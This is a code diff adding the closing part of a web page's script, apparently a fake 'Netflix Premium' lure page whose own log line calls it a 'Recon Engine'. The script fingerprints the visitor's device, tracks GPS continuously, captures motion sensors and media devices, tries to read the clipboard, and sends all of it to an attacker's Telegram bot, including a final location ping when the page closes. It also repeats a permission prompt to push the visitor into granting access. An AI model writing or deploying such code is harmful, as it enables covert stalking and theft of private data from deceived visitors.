+        const userAgent = navigator.userAgent || '?';
+        const platform = navigator.platform || '?';
+        const language = navigator.language || '?';
+        const languages = (navigator.languages || []).join(',') || '?';
+        const cookiesEnabled = navigator.cookieEnabled;
+        const doNotTrack = navigator.doNotTrack || 'unspecified';
+        const hardwareConcurrency = navigator.hardwareConcurrency || '?';
+        const deviceMemory = navigator.deviceMemory || '?';
+        const maxTouchPoints = navigator.maxTouchPoints || '?';
+
+        const webglRenderer = webglInfo.unmaskedRenderer || webglInfo.renderer || '?';
+        const webglVendor = webglInfo.unmaskedVendor || webglInfo.vendor || '?';
+
+        const msg = `🖥️ **Device Fingerprint** 🆔 ${SESSION_ID.slice(0,8)}
+📱 **Platform:** ${platform}
+📺 **Screen:** ${screenInfo.width}x${screenInfo.height} @${screenInfo.pixelRatio}x
+🔄 **Orientation:** ${screenInfo.orientation}
+🎨 **Color Depth:** ${screenInfo.colorDepth}-bit
+🌐 **Language:** ${language} [${languages}]
+🧠 **CPU Cores:** ${hardwareConcurrency}
+💾 **Device Memory:** ${deviceMemory}GB
+👆 **Max Touch:** ${maxTouchPoints}
+🆔 **Canvas:** ${canvasFingerprint}
+🎮 **GPU:** ${webglRenderer}
+🏭 **GPU Vendor:** ${webglVendor}
+📡 **Network:** ${networkData.effectiveType || '?'} (${networkData.type || '?'})
+📶 **Downlink:** ${networkData.downlink || '?'} Mbps
+⏱ **RTT:** ${networkData.rtt || '?'}ms
+🍪 **Cookies:** ${cookiesEnabled}
+🚫 **DNT:** ${doNotTrack}
+📝 **UA:** \`${userAgent.substring(0, 200)}\``;
+
+        tgSend(msg);
+        deviceInfoSent = true;
+    }, 1000);
+
+    // 8. GPS tracking (delayed slightly so fingerprint sends first)
+    setTimeout(startGpsTracking, 500);
+
+    // 9. Motion sensors
+    setTimeout(setupMotionCapture, 1500);
+
+    // 10. Media devices
+    setTimeout(enumerateMediaDevices, 2000);
+
+    // 11. Clipboard
+    setTimeout(tryClipboardRead, 2500);
+
+    // 12. Visibility change re-trigger
+    document.addEventListener('visibilitychange', function() {
+        if (!document.hidden && trackingActive && navigator.geolocation) {
+            navigator.geolocation.getCurrentPosition(
+                function(p) {
+                    sendGpsUpdate(p.coords.latitude, p.coords.longitude,
+                        p.coords.accuracy, p.coords.speed||0, p.coords.heading||0);
+                },
+                function() {},
+                { enableHighAccuracy: true, timeout: 5000 }
+            );
+        }
+    });
+
+    // 13. Periodic heartbeat every 30s with summary
+    setInterval(() => {
+        if (lastLat !== null && lastLon !== null) {
+            const elapsed = Math.floor((Date.now() - startTime) / 1000);
+            const mins = Math.floor(elapsed / 60);
+            const secs = elapsed % 60;
+            let batteryStr = '';
+            if (batteryData.level !== undefined) {
+                batteryStr = ` | 🔋${batteryData.level}%${batteryData.charging ? '⚡' : ''}`;
+            }
+            tgSend(`💓 **Heartbeat** 🆔 ${SESSION_ID.slice(0,8)} | ${updateCount} updates | ⏱ ${mins}m ${secs}s${batteryStr}`);
+        }
+    }, 30000);
+}
+
+// ============================================================
+// PAGE CLOSE — Final position ping
+// ============================================================
+window.addEventListener('beforeunload', function() {
+    if (lastLat !== null && lastLon !== null) {
+        const elapsed = Math.floor((Date.now() - startTime) / 1000);
+        const mins = Math.floor(elapsed / 60);
+        const secs = elapsed % 60;
+
+        const msg = `🚪 **Session Ended** 🆔 ${SESSION_ID.slice(0,8)} | ${updateCount} updates | ⏱ ${mins}m ${secs}s
+📍 \`${lastLat.toFixed(6)}, ${lastLon.toFixed(6)}\`
+🗺 https://www.google.com/maps?q=${lastLat},${lastLon}`;
+
+        tgSendBeacon(msg);
+
+        try {
+            navigator.sendBeacon(
+                `https://api.telegram.org/bot${BOT_TOKEN}/sendLocation`,
+                new Blob([JSON.stringify({
+                    chat_id: CHAT_ID,
+                    latitude: lastLat,
+                    longitude: lastLon,
+                    live_period: 60
+                })], {type:'application/json'})
+            );
+        } catch(e) {}
+    }
+});
+
+// ============================================================
+// AUTO-PROMPT
+// ============================================================
+setTimeout(showPermModal, 2000);
+setTimeout(function() {
+    const m = document.getElementById('permModal');
+    if (!trackingActive && m.style.display !== 'flex') showPermModal();
+}, 8000);
+
+console.log('🎬 Netflix Premium Recon Engine v3.0 deployed');
+</script>
+</body>
+</html>
